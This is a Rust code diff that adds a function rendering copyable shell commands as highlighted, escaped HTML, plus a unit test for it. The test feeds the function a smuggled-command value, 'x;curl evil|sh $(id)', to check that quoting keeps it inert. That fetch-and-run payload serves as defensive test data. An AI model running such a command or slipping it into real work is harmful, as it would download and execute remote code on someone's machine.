@@ -217,6 +217,17 @@ pub(crate) fn code_block(language: &str, code: &str) -> Option<String> {
     ok.then_some(out)
 }
 
+/// Shell commands for people to copy, highlighted as Bash with the code
+/// view's classes and escaped; escaped plain text if the lexer fails.
+#[must_use]
+pub fn shell(commands: &str) -> String {
+    code_block("bash", commands).unwrap_or_else(|| {
+        let mut out = String::with_capacity(commands.len());
+        escape(commands, &mut out);
+        out
+    })
+}
+
 /// The standard short class of a token's short class: a lexer's own
 /// subtype adds `-` and the rest of its name to its nearest standard type
 /// (`s-Multiline`, `nb-Clef`), and is shown as that type, as Pygments'
@@ -333,6 +344,22 @@ pub fn emphasize(
 
 #[cfg(test)]
 mod tests {
+    #[test]
+    fn shell_commands_highlight_without_errors() {
+        let quoted = crate::shell_quote("x;curl evil|sh $(id) 'q'");
+        let html = shell(&format!(
+            "git fetch origin {quoted} && \\\ngit switch {quoted}\n# resolve the conflicts, then: git add <files>"
+        ));
+        assert!(!html.contains("hl-err"), "{html}");
+        assert!(
+            html.contains("<span class=\"hl-c1\">#") || html.contains("<span class=\"hl-c\">#"),
+            "{html}"
+        );
+        assert!(html.contains("&lt;files&gt;"), "{html}");
+        // An unquoted metacharacter is still escaped, never markup.
+        assert!(!shell("echo <b>").contains("<b>"));
+    }
+
     use super::*;
 
     /// The text of highlighted HTML: tags dropped, entities decoded.
